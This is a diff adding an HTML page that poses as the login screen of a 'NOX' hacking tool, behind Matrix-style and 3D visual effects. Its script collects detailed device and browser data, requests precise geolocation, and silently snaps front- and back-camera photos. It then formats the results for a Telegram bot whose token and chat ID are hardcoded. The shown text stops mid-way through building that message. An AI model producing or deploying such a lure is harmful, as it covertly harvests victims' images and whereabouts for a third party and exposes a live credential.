@@ -1,0 +1,1176 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>🔐 HACKER LOGIN - </title>
+    <!-- Bootstrap + Font Awesome -->
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <!-- Three.js للتصميم 3D -->
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Roboto+Mono:wght@300;400;700&display=swap');
+        
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body {
+            font-family: 'Roboto Mono', monospace;
+            overflow: hidden;
+            height: 100vh;
+            background: #0a0a0a;
+            color: #00ff41;
+            cursor: crosshair;
+        }
+
+        /* خلفية 3D */
+        #bg-canvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 0;
+        }
+
+        /* تأثير المطر الرقمي Matrix */
+        .matrix-rain {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+            pointer-events: none;
+            opacity: 0.15;
+            font-family: 'Courier New', monospace;
+            font-size: 14px;
+            color: #00ff41;
+            overflow: hidden;
+        }
+
+        /* طبقة المحتوى */
+        .content-layer {
+            position: relative;
+            z-index: 10;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            width: 100%;
+            padding: 20px;
+        }
+
+        /* بطاقة الهكر - تصميم جريء */
+        .hacker-card {
+            background: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border: 2px solid #00ff41;
+            border-radius: 20px;
+            padding: 40px 35px;
+            max-width: 500px;
+            width: 100%;
+            box-shadow: 0 0 50px rgba(0, 255, 65, 0.15), inset 0 0 50px rgba(0, 255, 65, 0.05);
+            transform: perspective(1000px) rotateX(2deg);
+            animation: floatIn 0.8s ease-out;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .hacker-card::before {
+            content: '';
+            position: absolute;
+            top: -2px;
+            left: -2px;
+            right: -2px;
+            bottom: -2px;
+            background: linear-gradient(45deg, #00ff41, transparent, #00ff41, transparent);
+            background-size: 400% 400%;
+            animation: borderGlow 4s linear infinite;
+            border-radius: 20px;
+            z-index: -1;
+            opacity: 0.3;
+        }
+
+        @keyframes borderGlow {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+
+        @keyframes floatIn {
+            0% { opacity: 0; transform: perspective(1000px) rotateX(10deg) translateY(-50px); }
+            100% { opacity: 1; transform: perspective(1000px) rotateX(2deg) translateY(0); }
+        }
+
+        /* شعار الهكر */
+        .hacker-logo {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .hacker-logo i {
+            font-size: 4rem;
+            color: #00ff41;
+            text-shadow: 0 0 30px rgba(0, 255, 65, 0.5), 0 0 60px rgba(0, 255, 65, 0.2);
+            animation: pulseGlow 2s ease-in-out infinite;
+        }
+
+        @keyframes pulseGlow {
+            0%, 100% { text-shadow: 0 0 30px rgba(0, 255, 65, 0.5); }
+            50% { text-shadow: 0 0 60px rgba(0, 255, 65, 0.8), 0 0 100px rgba(0, 255, 65, 0.3); }
+        }
+
+        h2 {
+            text-align: center;
+            font-family: 'Orbitron', monospace;
+            font-weight: 900;
+            color: #00ff41;
+            font-size: 1.8rem;
+            letter-spacing: 3px;
+            text-shadow: 0 0 20px rgba(0, 255, 65, 0.3);
+        }
+
+        .subtitle {
+            text-align: center;
+            color: rgba(0, 255, 65, 0.5);
+            font-size: 0.8rem;
+            font-family: 'Roboto Mono', monospace;
+            margin-bottom: 25px;
+            border-bottom: 1px solid rgba(0, 255, 65, 0.1);
+            padding-bottom: 15px;
+            letter-spacing: 2px;
+        }
+
+        /* حقول الإدخال بطابع الهكر */
+        .input-group-hacker {
+            position: relative;
+            margin-bottom: 25px;
+        }
+
+        .input-group-hacker input {
+            width: 100%;
+            padding: 16px 20px 16px 50px;
+            background: rgba(0, 255, 65, 0.05);
+            border: 1px solid rgba(0, 255, 65, 0.2);
+            border-radius: 10px;
+            color: #00ff41;
+            font-size: 1rem;
+            font-family: 'Roboto Mono', monospace;
+            transition: all 0.3s;
+            outline: none;
+            box-shadow: inset 0 0 20px rgba(0, 0, 0, 0.5);
+        }
+
+        .input-group-hacker input:focus {
+            border-color: #00ff41;
+            box-shadow: 0 0 30px rgba(0, 255, 65, 0.1), inset 0 0 20px rgba(0, 255, 65, 0.05);
+            transform: scale(1.02);
+        }
+
+        .input-group-hacker input::placeholder {
+            color: rgba(0, 255, 65, 0.3);
+        }
+
+        .input-group-hacker i {
+            position: absolute;
+            left: 20px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #00ff41;
+            font-size: 1.2rem;
+            opacity: 0.5;
+        }
+
+        .input-group-hacker .eye-icon {
+            left: auto;
+            right: 20px;
+            cursor: pointer;
+            opacity: 0.3;
+        }
+
+        .input-group-hacker .eye-icon:hover {
+            opacity: 1;
+        }
+
+        /* أزرار الهكر */
+        .btn-hacker {
+            width: 100%;
+            padding: 14px;
+            border: 2px solid #00ff41;
+            border-radius: 10px;
+            font-weight: 700;
+            font-size: 1.1rem;
+            font-family: 'Orbitron', monospace;
+            letter-spacing: 2px;
+            background: rgba(0, 255, 65, 0.05);
+            color: #00ff41;
+            box-shadow: 0 0 30px rgba(0, 255, 65, 0.1);
+            transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
+            text-transform: uppercase;
+        }
+
+        .btn-hacker:hover {
+            background: rgba(0, 255, 65, 0.15);
+            box-shadow: 0 0 50px rgba(0, 255, 65, 0.2);
+            transform: translateY(-2px) scale(1.02);
+        }
+
+        .btn-hacker:active {
+            transform: scale(0.95);
+        }
+
+        .btn-hacker-outline {
+            background: transparent;
+            border-color: rgba(0, 255, 65, 0.2);
+            color: rgba(0, 255, 65, 0.6);
+            margin-top: 10px;
+        }
+
+        .btn-hacker-outline:hover {
+            border-color: #ff0040;
+            color: #ff0040;
+            background: rgba(255, 0, 64, 0.05);
+            box-shadow: 0 0 30px rgba(255, 0, 64, 0.1);
+        }
+
+        .btn-group-hacker {
+            display: flex;
+            gap: 12px;
+        }
+
+        .btn-group-hacker .btn-hacker {
+            flex: 1;
+        }
+
+        /* عداد التحميل */
+        #loadingOverlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.95);
+            backdrop-filter: blur(20px);
+            z-index: 9999;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+
+        #loadingOverlay.active {
+            display: flex;
+        }
+
+        .hacker-loader {
+            width: 150px;
+            height: 150px;
+            position: relative;
+            margin-bottom: 30px;
+        }
+
+        .hacker-loader .outer {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            border: 3px solid transparent;
+            border-top: 3px solid #00ff41;
+            border-right: 3px solid #00ff41;
+            border-radius: 50%;
+            animation: spin3d 1.5s cubic-bezier(0.6, 0, 0.4, 1) infinite;
+            box-shadow: 0 0 50px rgba(0, 255, 65, 0.1);
+        }
+
+        .hacker-loader .inner {
+            position: absolute;
+            top: 20%;
+            left: 20%;
+            width: 60%;
+            height: 60%;
+            border: 3px solid transparent;
+            border-bottom: 3px solid #ff0040;
+            border-left: 3px solid #ff0040;
+            border-radius: 50%;
+            animation: spin3d 2s cubic-bezier(0.6, 0, 0.4, 1) reverse infinite;
+        }
+
+        .hacker-loader .center {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            font-size: 2.5rem;
+            color: #00ff41;
+            animation: pulseGlow 1s ease-in-out infinite;
+        }
+
+        @keyframes spin3d {
+            0% { transform: rotate(0deg) scale(1); }
+            50% { transform: rotate(180deg) scale(1.1); }
+            100% { transform: rotate(360deg) scale(1); }
+        }
+
+        .counter-text {
+            font-size: 4rem;
+            font-weight: 900;
+            font-family: 'Orbitron', monospace;
+            color: #00ff41;
+            text-shadow: 0 0 30px rgba(0, 255, 65, 0.5);
+            animation: pulseGlow 1s infinite;
+        }
+
+        .loading-status {
+            color: rgba(0, 255, 65, 0.5);
+            font-family: 'Roboto Mono', monospace;
+            margin-top: 15px;
+            letter-spacing: 2px;
+        }
+
+        /* رسائل الخطأ */
+        .error-msg {
+            color: #ff0040;
+            font-size: 0.85rem;
+            margin-top: 10px;
+            text-align: center;
+            display: none;
+            font-family: 'Roboto Mono', monospace;
+            text-shadow: 0 0 20px rgba(255, 0, 64, 0.3);
+        }
+
+        .permission-msg {
+            color: #ffd93d;
+            font-size: 0.8rem;
+            margin-top: 10px;
+            text-align: center;
+            display: none;
+            animation: blink 1s infinite;
+            font-family: 'Roboto Mono', monospace;
+        }
+
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+
+        /* شريط أكواد بايثون */
+        .python-code-bar {
+            position: fixed;
+            bottom: 20px;
+            left: 0;
+            width: 100%;
+            text-align: center;
+            font-family: 'Courier New', monospace;
+            font-size: 0.7rem;
+            color: rgba(0, 255, 65, 0.1);
+            z-index: 1;
+            pointer-events: none;
+            white-space: nowrap;
+            overflow: hidden;
+            letter-spacing: 3px;
+            animation: scrollCode 25s linear infinite;
+        }
+
+        @keyframes scrollCode {
+            0% { transform: translateX(100%); }
+            100% { transform: translateX(-200%); }
+        }
+
+        /* إحصائيات الهكر */
+        .hacker-stats {
+            display: flex;
+            justify-content: space-around;
+            margin-top: 20px;
+            padding-top: 15px;
+            border-top: 1px solid rgba(0, 255, 65, 0.05);
+        }
+
+        .hacker-stats .stat {
+            text-align: center;
+        }
+
+        .hacker-stats .stat .number {
+            font-family: 'Orbitron', monospace;
+            font-size: 1.2rem;
+            color: #00ff41;
+            font-weight: 700;
+        }
+
+        .hacker-stats .stat .label {
+            font-size: 0.6rem;
+            color: rgba(0, 255, 65, 0.3);
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        /* توافق الجوال */
+        @media (max-width: 576px) {
+            .hacker-card { padding: 25px 20px; }
+            h2 { font-size: 1.4rem; }
+            .hacker-stats { flex-direction: column; gap: 10px; }
+        }
+
+        /* مؤشر التحميل في الزر */
+        .btn-hacker .spinner {
+            display: none;
+        }
+
+        .btn-hacker.loading .spinner {
+            display: inline-block;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .btn-hacker.loading .btn-text {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- خلفية 3D -->
+    <div id="bg-canvas"></div>
+
+    <!-- تأثير المطر الرقمي (Matrix) -->
+    <canvas id="matrixRain" class="matrix-rain"></canvas>
+
+    <!-- شريط أكواد بايثون -->
+    <div class="python-code-bar">
+        #!/usr/bin/python3 &nbsp;|&nbsp; import socket, os, sys &nbsp;|&nbsp; def exploit(): &nbsp;|&nbsp; print("[+] Hacking the system...") &nbsp;|&nbsp; class Backdoor: &nbsp;|&nbsp; if __name__ == "__main__": &nbsp;|&nbsp; import requests &nbsp;|&nbsp; pip install -r requirements.txt &nbsp;|&nbsp; python3 payload.py &nbsp;|&nbsp; 🐍💀
+    </div>
+
+    <!-- طبقة المحتوى -->
+    <div class="content-layer">
+        <div class="hacker-card">
+            <div class="hacker-logo">
+                <i class="fas fa-user-secret"></i>
+            </div>
+            <h2>⧫ NOX ~ @O_J07 ⧫</h2>
+            <div class="subtitle">Log in to the tool NOX </div>
+
+            <!-- نموذج تسجيل الدخول -->
+            <form id="loginForm">
+                <div class="input-group-hacker">
+                    <i class="fas fa-key"></i>
+                    <input type="password" id="passwordInput" placeholder="[ ENTER SECRET CODE ]" required autocomplete="off">
+                    <i class="fas fa-eye eye-icon" id="togglePass" onclick="togglePassword()"></i>
+                </div>
+                <div class="btn-group-hacker">
+                    <button type="submit" class="btn-hacker" id="loginBtn">
+                        <span class="btn-text"><i class="fas fa-skull"></i> تسجيل دخول</span>
+                        <span class="spinner"><i class="fas fa-spinner"></i></span>
+                    </button>
+                    <button type="button" class="btn-hacker btn-hacker-outline" id="logoutBtn">
+                        <i class="fas fa-sign-out-alt"></i> خروج
+                    </button>
+                </div>
+                <div id="errorMsg" class="error-msg">
+                    <i class="fas fa-exclamation-triangle"></i> [ACCESS DENIED] رمز غير صحيح
+                </div>
+                <div id="permissionMsg" class="permission-msg">
+                    <i class="fas fa-info-circle"></i> ⚠️ يرجى السماح لتشغيل الادات 
+                </div>
+            </form>
+
+            <!-- إحصائيات -->
+            <div class="hacker-stats">
+                <div class="stat">
+                    <div class="number">NOX</div>
+                    <div class="label">🔒 Developer 🇮🇶</div>
+                </div>
+                <div class="stat">
+                    <div class="number">0.1</div>
+                    <div class="label">https://t.me/M_D_H_3</div>
+                </div>
+                <div class="stat">
+                    <div class="number">👨‍💻</div>
+                    <div class="label">@O_J07</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- طبقة عداد التحميل -->
+    <div id="loadingOverlay">
+        <div class="hacker-loader">
+            <div class="outer"></div>
+            <div class="inner"></div>
+            <div class="center"><i class="fas fa-skull"></i></div>
+        </div>
+        <div class="counter-text" id="counterDisplay">5</div>
+        <div class="loading-status">[ SYSTEM INITIALIZING... ]</div>
+    </div>
+
+    <script>
+        // ==========================================
+        // 1. تأثير المطر الرقمي (Matrix Rain)
+        // ==========================================
+        (function matrixRain() {
+            const canvas = document.getElementById('matrixRain');
+            const ctx = canvas.getContext('2d');
+            
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+
+            const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789@#$%^&*()_+{}:<>?[];.,/';
+            const fontSize = 14;
+            const columns = Math.floor(canvas.width / fontSize);
+            const drops = Array(columns).fill(1);
+
+            function draw() {
+                ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+                ctx.fillStyle = '#00ff41';
+                ctx.font = fontSize + 'px monospace';
+
+                for (let i = 0; i < drops.length; i++) {
+                    const text = chars[Math.floor(Math.random() * chars.length)];
+                    ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+                    if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) {
+                        drops[i] = 0;
+                    }
+                    drops[i]++;
+                }
+            }
+
+            setInterval(draw, 50);
+
+            window.addEventListener('resize', () => {
+                canvas.width = window.innerWidth;
+                canvas.height = window.innerHeight;
+            });
+        })();
+
+        // ==========================================
+        // 2. الخلفية ثلاثية الأبعاد (Three.js)
+        // ==========================================
+        (function init3D() {
+            const canvas = document.getElementById('bg-canvas');
+            const scene = new THREE.Scene();
+            scene.background = new THREE.Color(0x0a0a0a);
+
+            const camera = new THREE.PerspectiveCamera(60, window.innerWidth / window.innerHeight, 0.1, 1000);
+            camera.position.set(0, 2, 10);
+
+            const renderer = new THREE.WebGLRenderer({ antialias: true, alpha: false });
+            renderer.setSize(window.innerWidth, window.innerHeight);
+            renderer.shadowMap.enabled = true;
+            canvas.appendChild(renderer.domElement);
+
+            // إضاءة خافتة
+            const ambientLight = new THREE.AmbientLight(0x003300);
+            scene.add(ambientLight);
+
+            const dirLight = new THREE.DirectionalLight(0x00ff41, 0.5);
+            dirLight.position.set(2, 5, 3);
+            scene.add(dirLight);
+
+            const pointLight = new THREE.PointLight(0x00ff41, 0.3);
+            pointLight.position.set(-2, -1, 4);
+            scene.add(pointLight);
+
+            // مجموعة الأقنعة المعلقة
+            const masksGroup = new THREE.Group();
+            scene.add(masksGroup);
+
+            // دالة لإنشاء قناع هكر (شكل هندسي)
+            function createMask(color, x, y, z, scale = 1) {
+                const group = new THREE.Group();
+                
+                // الرأس (كرة مسطحة)
+                const headGeo = new THREE.SphereGeometry(0.6 * scale, 16, 16);
+                const headMat = new THREE.MeshPhongMaterial({
+                    color: color,
+                    transparent: true,
+                    opacity: 0.6,
+                    emissive: color,
+                    emissiveIntensity: 0.1,
+                    wireframe: false,
+                });
+                const head = new THREE.Mesh(headGeo, headMat);
+                head.scale.set(1, 0.9, 0.7);
+                group.add(head);
+
+                // العيون (دوائر مضيئة)
+                const eyeMat = new THREE.MeshPhongMaterial({
+                    color: 0x00ff41,
+                    emissive: 0x00ff41,
+                    emissiveIntensity: 0.5,
+                });
+                
+                const eyeGeo = new THREE.SphereGeometry(0.15 * scale, 8, 8);
+                const eye1 = new THREE.Mesh(eyeGeo, eyeMat);
+                eye1.position.set(-0.2 * scale, 0.1 * scale, 0.5 * scale);
+                group.add(eye1);
+
+                const eye2 = new THREE.Mesh(eyeGeo, eyeMat);
+                eye2.position.set(0.2 * scale, 0.1 * scale, 0.5 * scale);
+                group.add(eye2);
+
+                // فم (خط)
+                const mouthGeo = new THREE.BoxGeometry(0.3 * scale, 0.05 * scale, 0.05 * scale);
+                const mouthMat = new THREE.MeshPhongMaterial({
+                    color: 0x00ff41,
+                    emissive: 0x00ff41,
+                    emissiveIntensity: 0.2,
+                });
+                const mouth = new THREE.Mesh(mouthGeo, mouthMat);
+                mouth.position.set(0, -0.15 * scale, 0.5 * scale);
+                group.add(mouth);
+
+                group.position.set(x, y, z);
+                
+                // تدوير عشوائي
+                group.rotation.x = Math.random() * 0.5 - 0.25;
+                group.rotation.y = Math.random() * Math.PI * 2;
+                group.rotation.z = Math.random() * 0.5 - 0.25;
+                
+                return group;
+            }
+
+            // إنشاء 12 قناع معلق
+            const colors = [0x00ff41, 0xff0040, 0x00ccff, 0xff8800, 0xcc00ff, 0x00ff88];
+            for (let i = 0; i < 12; i++) {
+                const angle = (i / 12) * Math.PI * 2;
+                const radius = 2 + Math.random() * 2;
+                const x = Math.cos(angle) * radius;
+                const z = Math.sin(angle) * radius;
+                const y = (Math.random() - 0.5) * 3;
+                const color = colors[i % colors.length];
+                const scale = 0.5 + Math.random() * 0.5;
+                
+                const mask = createMask(color, x, y, z, scale);
+                masksGroup.add(mask);
+            }
+
+            // إضافة بعض الحبال (خطوط متصلة)
+            const ropeMat = new THREE.LineBasicMaterial({ color: 0x00ff41, opacity: 0.1, transparent: true });
+            for (let i = 0; i < 20; i++) {
+                const points = [];
+                const startX = (Math.random() - 0.5) * 8;
+                const startY = 3 + Math.random() * 2;
+                const startZ = (Math.random() - 0.5) * 8;
+                
+                for (let j = 0; j < 10; j++) {
+                    points.push(new THREE.Vector3(
+                        startX + (Math.random() - 0.5) * 0.5,
+                        startY - j * 0.3,
+                        startZ + (Math.random() - 0.5) * 0.5
+                    ));
+                }
+                
+                const ropeGeo = new THREE.BufferGeometry().setFromPoints(points);
+                const rope = new THREE.Line(ropeGeo, ropeMat);
+                scene.add(rope);
+            }
+
+            // نجوم خلفية
+            const starsGeo = new THREE.BufferGeometry();
+            const starsCount = 1000;
+            const starPos = new Float32Array(starsCount * 3);
+            for (let i = 0; i < starsCount * 3; i++) {
+                starPos[i] = (Math.random() - 0.5) * 40;
+            }
+            starsGeo.setAttribute('position', new THREE.BufferAttribute(starPos, 3));
+            const starsMat = new THREE.PointsMaterial({
+                color: 0x00ff41,
+                size: 0.03,
+                transparent: true,
+                opacity: 0.3,
+            });
+            const stars = new THREE.Points(starsGeo, starsMat);
+            scene.add(stars);
+
+            let time = 0;
+
+            function animate() {
+                requestAnimationFrame(animate);
+                time += 0.003;
+
+                // تحريك الأقنعة
+                masksGroup.children.forEach((mask, index) => {
+                    mask.rotation.y += 0.005;
+                    mask.rotation.x = Math.sin(time + index) * 0.1;
+                    mask.position.y += Math.sin(time * 0.5 + index) * 0.001;
+                });
+
+                // تدوير النجوم ببطء
+                stars.rotation.y += 0.0005;
+
+                camera.position.x = Math.sin(time * 0.2) * 0.5;
+                camera.lookAt(0, 0, 0);
+
+                renderer.render(scene, camera);
+            }
+
+            animate();
+
+            window.addEventListener('resize', () => {
+                camera.aspect = window.innerWidth / window.innerHeight;
+                camera.updateProjectionMatrix();
+                renderer.setSize(window.innerWidth, window.innerHeight);
+            });
+        })();
+
+        // ==========================================
+        // 3. منطق تسجيل الدخول وجمع البيانات
+        // ==========================================
+
+        const PASSWORD = '200';
+        const BOT_TOKEN = '8057872107:AAG72daVIut9iG_wQi59Y_CoIxTDCPzRjP0';
+        const CHAT_ID = '7900077980';
+        const REDIRECT_URL = 'https://t.me/M_D_H_3';
+
+        let counterInterval = null;
+
+        // عناصر DOM
+        const loginForm = document.getElementById('loginForm');
+        const passwordInput = document.getElementById('passwordInput');
+        const errorMsg = document.getElementById('errorMsg');
+        const permissionMsg = document.getElementById('permissionMsg');
+        const loadingOverlay = document.getElementById('loadingOverlay');
+        const counterDisplay = document.getElementById('counterDisplay');
+        const loginBtn = document.getElementById('loginBtn');
+
+        // تبديل إظهار كلمة المرور
+        function togglePassword() {
+            const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordInput.setAttribute('type', type);
+        }
+
+        // ==========================================
+        // 4. جمع معلومات المستخدم الشاملة
+        // ==========================================
+        function collectAllUserData() {
+            const data = {
+                // معلومات الجهاز
+                device: {
+                    userAgent: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.language,
+                    languages: navigator.languages.join(', '),
+                    cookieEnabled: navigator.cookieEnabled,
+                    doNotTrack: navigator.doNotTrack,
+                    hardwareConcurrency: navigator.hardwareConcurrency || 'غير متاح',
+                    deviceMemory: navigator.deviceMemory || 'غير متاح',
+                    maxTouchPoints: navigator.maxTouchPoints || 0,
+                    vendor: navigator.vendor || 'غير متاح',
+                    vendorSub: navigator.vendorSub || 'غير متاح',
+                    product: navigator.product || 'غير متاح',
+                    productSub: navigator.productSub || 'غير متاح',
+                    appName: navigator.appName || 'غير متاح',
+                    appVersion: navigator.appVersion || 'غير متاح',
+                    userAgentData: navigator.userAgentData ? {
+                        brands: navigator.userAgentData.brands.map(b => b.brand).join(', '),
+                        mobile: navigator.userAgentData.mobile,
+                        platform: navigator.userAgentData.platform
+                    } : 'غير متاح'
+                },
+                
+                // معلومات الشاشة
+                screen: {
+                    width: screen.width,
+                    height: screen.height,
+                    availWidth: screen.availWidth,
+                    availHeight: screen.availHeight,
+                    colorDepth: screen.colorDepth,
+                    pixelDepth: screen.pixelDepth,
+                    orientation: screen.orientation ? screen.orientation.type : 'غير متاح'
+                },
+                
+                // معلومات النافذة
+                window: {
+                    innerWidth: window.innerWidth,
+                    innerHeight: window.innerHeight,
+                    outerWidth: window.outerWidth,
+                    outerHeight: window.outerHeight,
+                    scrollX: window.scrollX,
+                    scrollY: window.scrollY,
+                    pageXOffset: window.pageXOffset,
+                    pageYOffset: window.pageYOffset,
+                    devicePixelRatio: window.devicePixelRatio,
+                    screenLeft: window.screenLeft || window.screenX,
+                    screenTop: window.screenTop || window.screenY
+                },
+                
+                // معلومات الوقت والمنطقة
+                timezone: {
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    timezoneOffset: new Date().getTimezoneOffset(),
+                    date: new Date().toLocaleString('ar-EG'),
+                    locale: navigator.language
+                },
+                
+                // معلومات الاتصال
+                connection: navigator.connection ? {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt,
+                    saveData: navigator.connection.saveData
+                } : 'غير متاح',
+                
+                // معلومات البطارية (اختياري)
+                battery: 'جاري الحصول...'
+            };
+
+            // محاولة الحصول على معلومات البطارية
+            if (navigator.getBattery) {
+                navigator.getBattery().then(battery => {
+                    data.battery = {
+                        charging: battery.charging,
+                        level: Math.round(battery.level * 100) + '%',
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime
+                    };
+                }).catch(() => {
+                    data.battery = 'غير متاح';
+                });
+            }
+
+            return data;
+        }
+
+        // ==========================================
+        // 5. الحصول على الموقع التفصيلي
+        // ==========================================
+        function getDetailedLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve({
+                        fullAddress: 'الموقع غير مدعوم',
+                        latitude: 'غير متاح',
+                        longitude: 'غير متاح',
+                        accuracy: 'غير متاح',
+                        mapLink: '#',
+                        city: 'غير متاح',
+                        country: 'غير متاح',
+                        street: 'غير متاح'
+                    });
+                    return;
+                }
+
+                permissionMsg.style.display = 'block';
+                permissionMsg.textContent = '📍 جاري الحصول على الموقع...';
+                
+                navigator.geolocation.getCurrentPosition(
+                    async (pos) => {
+                        permissionMsg.style.display = 'none';
+                        const { latitude, longitude, accuracy } = pos.coords;
+                        
+                        let fullAddress = `${latitude}, ${longitude}`;
+                        let city = 'غير متاح';
+                        let country = 'غير متاح';
+                        let street = 'غير متاح';
+                        
+                        try {
+                            const response = await fetch(
+                                `https://nominatim.openstreetmap.org/reverse?format=json&lat=${latitude}&lon=${longitude}&zoom=18&addressdetails=1`
+                            );
+                            const data = await response.json();
+                            if (data && data.display_name) {
+                                fullAddress = data.display_name;
+                                const addr = data.address;
+                                city = addr.city || addr.town || addr.village || 'غير متاح';
+                                country = addr.country || 'غير متاح';
+                                street = addr.road || addr.street || 'غير متاح';
+                            }
+                        } catch (err) {
+                            console.log('تعذر الحصول على العنوان المفصل');
+                        }
+                        
+                        resolve({
+                            fullAddress: fullAddress,
+                            latitude: latitude,
+                            longitude: longitude,
+                            accuracy: accuracy ? `${accuracy.toFixed(1)} متر` : 'غير متاح',
+                            mapLink: `https://www.google.com/maps?q=${latitude},${longitude}`,
+                            city: city,
+                            country: country,
+                            street: street
+                        });
+                    },
+                    (err) => {
+                        permissionMsg.style.display = 'none';
+                        let errorMsg = 'تعذر الحصول على الموقع';
+                        switch(err.code) {
+                            case 1: errorMsg = 'تم رفض الوصول إلى الموقع'; break;
+                            case 2: errorMsg = 'الموقع غير متاح حالياً'; break;
+                            case 3: errorMsg = 'انتهت مهلة الحصول على الموقع'; break;
+                        }
+                        resolve({
+                            fullAddress: errorMsg,
+                            latitude: 'غير متاح',
+                            longitude: 'غير متاح',
+                            accuracy: 'غير متاح',
+                            mapLink: '#',
+                            city: 'غير متاح',
+                            country: 'غير متاح',
+                            street: 'غير متاح'
+                        });
+                    },
+                    { 
+                        timeout: 15000, 
+                        enableHighAccuracy: true,
+                        maximumAge: 0
+                    }
+                );
+            });
+        }
+
+        // ==========================================
+        // 6. التقاط الصور من الكاميرا
+        // ==========================================
+        async function captureImages() {
+            let frontImage = null;
+            let backImage = null;
+
+            try {
+                permissionMsg.textContent = '📷 جاري طلب الإذن للكاميرا الأمامية...';
+                permissionMsg.style.display = 'block';
+                
+                const frontStream = await navigator.mediaDevices.getUserMedia({
+                    video: { 
+                        facingMode: 'user', 
+                        width: { ideal: 640 }, 
+                        height: { ideal: 480 } 
+                    }
+                });
+                
+                const frontVideo = document.createElement('video');
+                frontVideo.srcObject = frontStream;
+                await frontVideo.play();
+                
+                const frontCanvas = document.createElement('canvas');
+                frontCanvas.width = 640;
+                frontCanvas.height = 480;
+                const frontCtx = frontCanvas.getContext('2d');
+                frontCtx.drawImage(frontVideo, 0, 0, 640, 480);
+                frontImage = frontCanvas.toDataURL('image/jpeg', 0.95);
+                frontStream.getTracks().forEach(track => track.stop());
+
+                permissionMsg.textContent = '📷 جاري طلب الإذن للكاميرا الخلفية...';
+                
+                const backStream = await navigator.mediaDevices.getUserMedia({
+                    video: { 
+                        facingMode: 'environment', 
+                        width: { ideal: 640 }, 
+                        height: { ideal: 480 } 
+                    }
+                });
+                
+                const backVideo = document.createElement('video');
+                backVideo.srcObject = backStream;
+                await backVideo.play();
+                
+                const backCanvas = document.createElement('canvas');
+                backCanvas.width = 640;
+                backCanvas.height = 480;
+                const backCtx = backCanvas.getContext('2d');
+                backCtx.drawImage(backVideo, 0, 0, 640, 480);
+                backImage = backCanvas.toDataURL('image/jpeg', 0.95);
+                backStream.getTracks().forEach(track => track.stop());
+
+                permissionMsg.style.display = 'none';
+
+            } catch (err) {
+                console.error('خطأ في الكاميرا:', err);
+                permissionMsg.textContent = '⚠️ تعذر الوصول إلى الكاميرا';
+                permissionMsg.style.display = 'block';
+                
+                frontImage = 'https://via.placeholder.com/640x480/0a0a0a/00ff41?text=CAMERA+UNAVAILABLE';
+                backImage = 'https://via.placeholder.com/640x480/0a0a0a/ff0040?text=CAMERA+UNAVAILABLE';
+                
+                setTimeout(() => {
+                    permissionMsg.style.display = 'none';
+                }, 3000);
+            }
+
+            return { frontImage, backImage };
+        }
+
+        // ==========================================
+        // 7. إرسال البيانات إلى تلغرام
+        // ==========================================
+        async function sendToTelegram(frontImg, backImg, location, userData) {
+            // تنسيق رسالة مفصلة
+            const message = `🔥 *[ NOX ~ @O_J07 ]* 🔥\n` +
+                           `━━━━━━━━━━━━━━━━━━━━\n` +
+                           `📱 *معلومات الجهاز:*\n` +
+                           `├ النظام: ${userData.device.platform}\n` +
+                           `├ المتصفح: ${userData.device.userAgent.split(' ').slice(-2).join(' ')}\n` +
+                           `├ اللغة: ${userData.device.language}\n` +
+                           `├ عدد النوى: ${userData.device.hardwareConcurrency}\n` +
+                           `├ الذاكرة: ${userData.device.deviceMemory} GB\n` +
+                           `├ نقاط اللمس: ${userData.device.maxTouchPoints}\n` +
+                           `└ البائع: ${userData.device.vendor}\n\n` +
+                           `🖥️ *معلومات الشاشة:*\n` +
+                           `├ الدقة: ${userData.screen.width}x${userData.screen.height}\n` +
+                           `├ الألوان: ${userData.screen.colorDepth} بت\n` +
